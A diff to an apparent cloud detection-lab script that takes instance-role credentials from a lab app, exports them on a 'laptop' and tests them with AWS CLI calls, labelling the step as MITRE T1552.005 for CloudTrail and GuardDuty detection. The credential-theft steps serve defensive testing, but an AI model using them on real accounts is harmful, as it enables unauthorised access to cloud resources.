@@ -48,7 +48,7 @@ creds=$(AWS_PROFILE=$AWS_PROFILE "$LAB_ROOT/scripts/ssm-run.sh" app "$step" | gr
   unset AWS_PROFILE
   export AWS_ACCESS_KEY_ID=$(jq -r .AccessKeyId <<<"$creds") AWS_SECRET_ACCESS_KEY=$(jq -r .SecretAccessKey <<<"$creds") AWS_SESSION_TOKEN=$(jq -r .Token <<<"$creds")
   aws sts get-caller-identity --query Arn --output text | sed -E 's/[0-9]{12}/<acct>/'
-  aws ec2 describe-instances --region us-west-2 --query 'length(Reservations)' --output text 2>&1 | tail -1
+  aws ec2 describe-instances --region us-west-2 --query 'length(Reservations)' --output text 2>&1 | tail -1 || true  # denied is expected
 )
 unset creds; e=$(now)
 label cloud-1 ec2-steal-instance-credentials "Instance credentials used from outside AWS" T1552.005 credential-access "laptop:stolen-creds" "lab-app:instance-role" "$s" "$e" "cloudtrail|guardduty"
